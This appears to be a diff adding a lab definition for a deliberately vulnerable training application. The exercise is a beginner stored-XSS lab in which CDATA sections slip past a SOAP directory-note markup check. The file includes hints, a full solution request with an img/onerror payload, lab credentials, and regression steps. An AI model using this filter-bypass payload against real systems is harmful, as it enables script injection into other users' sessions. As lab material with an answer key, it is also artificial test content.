@@ -1,0 +1,144 @@
+id: soap-note-cdata
+order: 43
+title: CDATA past the directory sync's markup check
+category: soap-api
+technique: filter-bypass
+api: soap
+api_entry:
+  type: SOAP API
+  endpoint: /soap/DirectorySync
+  docs: /soap/DirectorySync?wsdl
+difficulty: beginner
+summary: DirectorySync refuses directory notes with markup, and the Directory page trusts that check.
+description: |
+  The **Directory** (People → Directory) shows each member's directory note, set through the DirectorySync SOAP
+  service (`UpdateDirectoryNote`). The service checks that notes are plain text, and refuses `<` and `>` however
+  you write them in XML. Find a way to send markup that the check does not see.
+
+  Make script run when **Priya Shah** opens the Directory.
+application:
+  feature: Directory notes
+  route: /directory
+  method: POST /soap/DirectorySync UpdateDirectoryNote (store) → GET /directory (render)
+vulnerable_input:
+  source: SOAP request body, UpdateDirectoryNote
+  name: Note
+output_context: HTML element content (note under the member's name)
+sink: noteHtml() in routes/directory.js, printed with <%- %> in views/directory.ejs
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-184
+      name: Incomplete List of Disallowed Inputs
+learning_objectives:
+  - Know the ways XML can carry characters - text, entity and character references, CDATA sections.
+  - See how a check written against parser events can miss a node type.
+  - Understand why output encoding, not an input check, is the fix.
+prerequisites:
+  - Completed "Stored XSS in a calendar event published over SOAP".
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens while Priya views /directory.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/directory$
+  victim_steps:
+    - login: victim
+    - goto: /directory
+    - wait: 1000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset soap-note-cdata). Directory notes are restored from the seed data.
+  control_api: 'POST /control/activate {"labId": "soap-note-cdata", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/soap/directory.js
+    - services/app/src/routes/directory.js
+  region: lab:soap-note-cdata
+  vulnerable: The check reads only the text nodes of the Note element, so a CDATA section is never checked; the Directory page prints notes unencoded.
+  secure: The check reads the element's whole value (text and CDATA), and the page HTML-encodes notes.
+  secure_reference: services/app/src/soap/directory.js and services/app/src/routes/directory.js (#region lab:soap-note-cdata, secure branches)
+  data_flow:
+    - 'Source: POST /soap/DirectorySync, UpdateDirectoryNote/Note containing <![CDATA[ … ]]>'
+    - 'Filter (missed): checkedNote() tests only nodes of type text; the CDATA node is not tested'
+    - 'Storage: directory_notes.note (text and CDATA joined)'
+    - 'Sink: <div class="small note-body"><%- n.noteHtml %></div> on /directory'
+  root_cause: >-
+    The filter and the storage read the element differently: the filter looked at text nodes, the stored value
+    joined text and CDATA. And the page relied on the filter instead of encoding.
+  remediation: >-
+    Validate the same value that you store (after parsing), and encode at output regardless of input checks.
+hints:
+  - Send a note with <b> written as &lt;b&gt;. And as a character reference, &#60;b&#62;. What happens?
+  - XML has one more way to write character data without escaping it.
+  - Wrap your markup in a CDATA section.
+solution:
+  payload: '<![CDATA[<img src=x onerror=alert(document.domain)>]]>'
+  walkthrough: |
+    1. `UpdateDirectoryNote` with `<Note>&lt;b&gt;hi</Note>` (or `&#60;b&#62;hi`) is refused with the fault
+       "Note must be plain text (no < or >)": the parser decodes both before the check.
+    2. Put the markup in a CDATA section instead:
+       ```http
+       POST /soap/DirectorySync HTTP/1.1
+       Host: localhost:8280
+       Content-Type: text/xml; charset=utf-8
+       SOAPAction: "urn:halcyon-logistics:directory-sync:v3/UpdateDirectoryNote"
+
+       <?xml version="1.0" encoding="utf-8"?>
+       <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+         <soap:Header>
+           <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+             <wsse:UsernameToken>
+               <wsse:Username>alex.rivera</wsse:Username>
+               <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+             </wsse:UsernameToken>
+           </wsse:Security>
+         </soap:Header>
+         <soap:Body>
+           <UpdateDirectoryNote xmlns="urn:halcyon-logistics:directory-sync:v3">
+             <Note><![CDATA[<img src=x onerror=alert(document.domain)>]]></Note>
+           </UpdateDirectoryNote>
+         </soap:Body>
+       </soap:Envelope>
+       ```
+       Send it from **Developers → API console** (method POST, the path, the headers and the body), or save the body to a file and use `curl -X POST http://localhost:8280/soap/DirectorySync -H "Content-Type: …" -H "SOAPAction: …" --data-binary @body.xml`.
+    3. The answer is `UpdateDirectoryNoteResponse`. Open **People → Directory**: the alert fires.
+    4. Run the victim simulation: Priya opens the Directory.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /developers/console
+    - select:
+        selector: '#console-method'
+        value: POST
+    - fill:
+        selector: '#console-url'
+        value: /soap/DirectorySync
+    - fill:
+        selector: '#console-headers'
+        value: |-
+          Content-Type: text/xml; charset=utf-8
+          SOAPAction: "urn:halcyon-logistics:directory-sync:v3/UpdateDirectoryNote"
+    - fill:
+        selector: '#console-body'
+        value: |-
+          <?xml version="1.0" encoding="utf-8"?>
+          <soap:Envelope xmlns:soap="http://schemas.xmlsoap.org/soap/envelope/">
+            <soap:Header>
+              <wsse:Security xmlns:wsse="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-wssecurity-secext-1.0.xsd">
+                <wsse:UsernameToken>
+                  <wsse:Username>alex.rivera</wsse:Username>
+                  <wsse:Password Type="http://docs.oasis-open.org/wss/2004/01/oasis-200401-wss-username-token-profile-1.0#PasswordText">nexa-lab-2026</wsse:Password>
+                </wsse:UsernameToken>
+              </wsse:Security>
+            </soap:Header>
+            <soap:Body>
+              <UpdateDirectoryNote xmlns="urn:halcyon-logistics:directory-sync:v3">
+                <Note><![CDATA[<img src=x onerror=alert(document.domain)>]]></Note>
+              </UpdateDirectoryNote>
+            </soap:Body>
+          </soap:Envelope>
+    - click: '#console-send'
+    - waitFor: '#console-response[data-done="1"]'
